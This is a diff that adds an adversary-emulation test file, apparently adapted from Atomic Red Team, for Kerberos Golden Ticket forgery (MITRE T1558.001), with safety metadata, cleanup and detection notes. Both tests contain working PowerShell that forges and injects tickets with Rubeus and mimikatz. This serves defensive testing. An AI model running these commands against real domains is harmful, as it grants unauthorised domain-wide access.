@@ -1,0 +1,144 @@
+attack_technique: T1558.001
+display_name: 'Steal or Forge Kerberos Tickets: Golden Ticket'
+tactics:
+  - credential-access
+description: Adversaries with the krbtgt key forge Kerberos TGTs for any user, giving them domain-wide access that
+  survives password resets of that user.
+defenses:
+  - Protecting domain controllers and rotating the krbtgt key twice after a compromise.
+  - Detections for forged ticket anomalies.
+tests:
+  - id: 2aedded3-61f6-4972-916e-421d1d9eba3e
+    name: Golden ticket forged with Rubeus and passed
+    description: Forges a golden ticket with Rubeus golden /ldap (looking up the user's details in AD), imports it
+      with Rubeus ptt and requests SYSVOL.
+    source:
+      type: art
+      art_guid: e42d33cd-205c-4acf-ab59-a9f38f6bad9c
+      art_name: Crafting Active Directory golden tickets with Rubeus
+      changes: Forges and passes the ticket in the test's own session after purging its tickets, instead of ART's
+        runas /netonly session (runas does not read a password from a pipe, so that session never starts); cleanup
+        purges the session's tickets again (Windows gets fresh ones when needed); output stays out of reports because
+        a real krbtgt key may be used; Rubeus comes from the manifest; the ticket file goes to a private folder and
+        is deleted; success checks Rubeus imported it.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      account:
+        description: User to forge the ticket for.
+        type: string
+        default: $env:USERNAME
+      krbtgt_aes256_key:
+        description: krbtgt AES256 key to sign with (the default is ART's made-up key; real access needs the real
+          key, which is a secret).
+        type: string
+        default: b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9
+    dependencies:
+      - tool: rubeus-art
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1558.001"
+        New-Item -ItemType Directory -Force -Path $d | Out-Null
+        Set-Location $d
+        $dc = $env:LOGONSERVER.TrimStart("\") + "." + $env:USERDNSDOMAIN
+        & "#{tool:rubeus-art}" golden /aes256:#{krbtgt_aes256_key} /ldap /user:#{account} /dc:$dc /printcmd /outfile:golden | Out-Null
+        $k = Get-ChildItem $d -Filter "golden_*" | Sort-Object LastWriteTime -Descending | Select-Object -First 1
+        if (-not $k) { Write-Error "Rubeus did not write a ticket"; exit 1 }
+        klist purge | Out-Null
+        $out = & "#{tool:rubeus-art}" ptt /ticket:$($k.FullName) | Out-String
+        dir "\\$dc\SYSVOL" 2>&1 | Out-Null
+        if ($out -notmatch "Ticket successfully imported") { exit 1 }
+        exit 0
+    success_criteria: Rubeus imports the forged ticket.
+    cleanup:
+      shell: powershell
+      command: |
+        klist purge | Out-Null
+        Set-Location $env:TEMP
+        Remove-Item "$env:TEMP\simtest-T1558.001" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-T1558.001") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Kerberos service requests (4769) using TGTs that were never issued (no matching 4768), tickets with
+        unusual lifetimes or encryption, mimikatz kerberos::golden and Rubeus golden on endpoints.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1558/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.001/T1558.001.yaml
+
+  - id: ee8bf97a-a59e-4c0f-bcd9-e3461a981465
+    name: Golden ticket forged and injected with mimikatz
+    description: Forges a Kerberos TGT for a made-up user with the krbtgt key using mimikatz kerberos::golden /ptt,
+      then requests SYSVOL with it.
+    source:
+      type: art
+      art_guid: 9726592a-dabc-4d4d-81cd-44070008b3af
+      art_name: Crafting Active Directory golden tickets with mimikatz
+      changes: Forges and passes the ticket in the test's own session after purging its tickets, instead of ART's
+        runas /netonly session (runas does not read a password from a pipe, so that session never starts); cleanup
+        purges the session's tickets again (Windows gets fresh ones when needed); output stays out of reports because
+        a real krbtgt key may be used; mimikatz comes from the hash-pinned manifest; success checks mimikatz submitted
+        the ticket (with ART's made-up key, the SYSVOL request then fails, which is expected).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      account:
+        description: User name to put in the ticket.
+        type: string
+        default: goldenticketfakeuser
+      krbtgt_aes256_key:
+        description: krbtgt AES256 key to sign with (the default is ART's made-up key; real access needs the real
+          key, which is a secret).
+        type: string
+        default: b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9
+    dependencies:
+      - tool: mimikatz
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $domain = (Get-CimInstance Win32_ComputerSystem).Domain
+        $sid = (New-Object Security.Principal.NTAccount "$domain\krbtgt").Translate([Security.Principal.SecurityIdentifier]).Value
+        $sid = $sid.Substring(0, $sid.LastIndexOf("-"))
+        klist purge | Out-Null
+        $out = & "#{tool:mimikatz}" "kerberos::golden /domain:$domain /sid:$sid /aes256:#{krbtgt_aes256_key} /user:#{account} /ptt" "exit" 2>&1 | Out-String
+        dir "\\$domain\SYSVOL" 2>&1 | Out-Null
+        klist | Out-String | Write-Output
+        if ($out -notmatch "successfully submitted") { exit 1 }
+        exit 0
+    success_criteria: mimikatz reports the golden ticket submitted for the current session.
+    cleanup:
+      shell: powershell
+      command: |
+        klist purge | Out-Null
+      verify: exit 0
+    analyst_notes:
+      triage: Kerberos service requests (4769) using TGTs that were never issued (no matching 4768), tickets with
+        unusual lifetimes or encryption, mimikatz kerberos::golden and Rubeus golden on endpoints.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1558/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.001/T1558.001.yaml
